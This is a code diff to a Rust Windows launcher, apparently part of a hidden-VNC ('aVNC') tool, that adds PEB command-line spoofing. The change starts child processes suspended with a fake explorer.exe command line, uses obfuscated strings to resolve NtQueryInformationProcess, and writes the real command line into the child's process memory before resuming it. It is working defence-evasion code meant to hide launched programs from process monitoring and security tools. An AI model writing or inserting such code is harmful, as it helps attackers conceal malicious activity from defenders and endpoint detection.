@@ -346,6 +346,61 @@ fn create_env_block(appdata: &str, local_appdata: &str) -> Vec<u16> {
 }
 
 #[cfg(windows)]
+#[repr(C)]
+pub struct UNICODE_STRING {
+    pub length: u16,
+    pub maximum_length: u16,
+    pub _padding: u32,
+    pub buffer: *mut u16,
+}
+
+#[cfg(windows)]
+#[repr(C)]
+pub struct RTL_USER_PROCESS_PARAMETERS {
+    pub maximum_length: u32,
+    pub length: u32,
+    pub flags: u32,
+    pub debug_flags: u32,
+    pub console_handle: usize,
+    pub console_flags: u32,
+    pub _padding: u32,
+    pub standard_input: usize,
+    pub standard_output: usize,
+    pub standard_error: usize,
+    pub current_directory: [u8; 24],
+    pub dll_path: UNICODE_STRING,
+    pub image_path_name: UNICODE_STRING,
+    pub command_line: UNICODE_STRING,
+}
+
+#[cfg(windows)]
+#[repr(C)]
+pub struct PEB {
+    pub inherited_address_space: u8,
+    pub read_image_file_exec_options: u8,
+    pub being_debugged: u8,
+    pub bit_field: u8,
+    pub _padding: u32,
+    pub mutant: usize,
+    pub image_base_address: *mut std::ffi::c_void,
+    pub ldr: *mut std::ffi::c_void,
+    pub process_parameters: *mut RTL_USER_PROCESS_PARAMETERS,
+}
+
+#[cfg(windows)]
+#[repr(C)]
+pub struct PROCESS_BASIC_INFORMATION {
+    pub exit_status: i32,
+    pub _padding1: u32,
+    pub peb_base_address: *mut PEB,
+    pub affinity_mask: usize,
+    pub base_priority: i32,
+    pub _padding2: u32,
+    pub unique_process_id: usize,
+    pub inherited_from_unique_process_id: usize,
+}
+
+#[cfg(windows)]
 pub fn spawn_isolated_app(
     raw_path: &str,
     job_guard: &mut JobGuard,
@@ -439,7 +494,19 @@ pub fn spawn_isolated_app(
     let mut cmdline_utf16: Vec<u16> = full_cmdline.encode_utf16().collect();
     cmdline_utf16.push(0);
     
-    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList};
+    let mut resolved_program_utf16: Vec<u16> = resolved_program.encode_utf16().collect();
+    resolved_program_utf16.push(0);
+    
+    let real_len = cmdline_utf16.len() - 1;
+    let mut dummy_cmdline = String::from("\"C:\\Windows\\System32\\explorer.exe\"");
+    if real_len > dummy_cmdline.encode_utf16().count() {
+        let pad_len = real_len - dummy_cmdline.encode_utf16().count();
+        dummy_cmdline.push_str(&" ".repeat(pad_len));
+    }
+    let mut dummy_cmdline_utf16: Vec<u16> = dummy_cmdline.encode_utf16().collect();
+    dummy_cmdline_utf16.push(0);
+    
+    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList, CREATE_SUSPENDED};
     use windows::Win32::UI::WindowsAndMessaging::SW_SHOWMAXIMIZED;
     use windows::Win32::System::Threading::{PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, STARTUPINFOEXW};
     use windows::Win32::Foundation::{HANDLE, CloseHandle, BOOL};
@@ -492,7 +559,7 @@ pub fn spawn_isolated_app(
     let mut attr_list = vec![0u8; attr_size];
     let lp_attr_list = windows::Win32::System::Threading::LPPROC_THREAD_ATTRIBUTE_LIST(attr_list.as_mut_ptr() as *mut _);
     
-    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT;
+    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT | CREATE_SUSPENDED;
     
     unsafe {
         if InitializeProcThreadAttributeList(lp_attr_list, 1, 0, &mut attr_size).is_ok() {
@@ -519,8 +586,8 @@ pub fn spawn_isolated_app(
 
     unsafe {
         CreateProcessW(
-            PCWSTR::null(),
-            PWSTR(cmdline_utf16.as_mut_ptr()),
+            PCWSTR(resolved_program_utf16.as_ptr()),
+            PWSTR(dummy_cmdline_utf16.as_mut_ptr()),
             None,
             None,
             BOOL(0),
@@ -540,6 +607,80 @@ pub fn spawn_isolated_app(
         if process_flags & windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT != windows::Win32::System::Threading::PROCESS_CREATION_FLAGS(0) {
             DeleteProcThreadAttributeList(lp_attr_list);
         }
+
+        // PEB Spoofing for Command Line
+        use windows::Win32::System::Diagnostics::Debug::{ReadProcessMemory, WriteProcessMemory};
+        let ntdll_name: Vec<u16> = obf_macro::obf!("ntdll.dll").as_str().encode_utf16().chain(std::iter::once(0)).collect();
+        let ntdll = windows::Win32::System::LibraryLoader::GetModuleHandleW(PCWSTR(ntdll_name.as_ptr())).unwrap_or_default();
+        if !ntdll.is_invalid() {
+            let func_name = std::ffi::CString::new(obf_macro::obf!("NtQueryInformationProcess").as_str()).unwrap();
+            if let Some(ptr) = windows::Win32::System::LibraryLoader::GetProcAddress(ntdll, windows::core::PCSTR(func_name.as_ptr() as *const u8)) {
+                let nt_query_information_process: extern "system" fn(
+                    HANDLE,
+                    u32,
+                    *mut std::ffi::c_void,
+                    u32,
+                    *mut u32,
+                ) -> i32 = std::mem::transmute(ptr);
+
+                let mut pbi = PROCESS_BASIC_INFORMATION {
+                    exit_status: 0,
+                    _padding1: 0,
+                    peb_base_address: std::ptr::null_mut(),
+                    affinity_mask: 0,
+                    base_priority: 0,
+                    _padding2: 0,
+                    unique_process_id: 0,
+                    inherited_from_unique_process_id: 0,
+                };
+                
+                let mut ret_len = 0;
+                let status = nt_query_information_process(
+                    pi.hProcess,
+                    0, // ProcessBasicInformation
+                    &mut pbi as *mut _ as *mut std::ffi::c_void,
+                    std::mem::size_of::<PROCESS_BASIC_INFORMATION>() as u32,
+                    &mut ret_len,
+                );
+
+                if status >= 0 && !pbi.peb_base_address.is_null() {
+                    let mut peb = std::mem::MaybeUninit::<PEB>::uninit();
+                    let mut bytes_read = 0;
+                    if ReadProcessMemory(pi.hProcess, pbi.peb_base_address as *const _, peb.as_mut_ptr() as *mut _, std::mem::size_of::<PEB>(), Some(&mut bytes_read)).is_ok() {
+                        let peb = peb.assume_init();
+                        if !peb.process_parameters.is_null() {
+                            let mut params = std::mem::MaybeUninit::<RTL_USER_PROCESS_PARAMETERS>::uninit();
+                            if ReadProcessMemory(pi.hProcess, peb.process_parameters as *const _, params.as_mut_ptr() as *mut _, std::mem::size_of::<RTL_USER_PROCESS_PARAMETERS>(), Some(&mut bytes_read)).is_ok() {
+                                let mut params = params.assume_init();
+                                
+                                let real_byte_len = ((cmdline_utf16.len() - 1) * 2) as u16;
+                                let mut bytes_written = 0;
+                                let _ = WriteProcessMemory(
+                                    pi.hProcess,
+                                    params.command_line.buffer as *mut _,
+                                    cmdline_utf16.as_ptr() as *const _,
+                                    real_byte_len as usize + 2, // Include null
+                                    Some(&mut bytes_written)
+                                );
+                                
+                                params.command_line.length = real_byte_len;
+                                let p_cmdline_length = peb.process_parameters as usize + 0x70; // Offset of CommandLine
+                                let _ = WriteProcessMemory(
+                                    pi.hProcess,
+                                    p_cmdline_length as *mut _,
+                                    &params.command_line.length as *const _ as *const _,
+                                    2,
+                                    Some(&mut bytes_written)
+                                );
+                                tracing::info!("aVNC: PEB spoofed command line successfully");
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        
+        let _ = windows::Win32::System::Threading::ResumeThread(pi.hThread);
         
         if let Some(job) = job_guard.handle {
             let _ = windows::Win32::System::JobObjects::AssignProcessToJobObject(job, pi.hProcess);
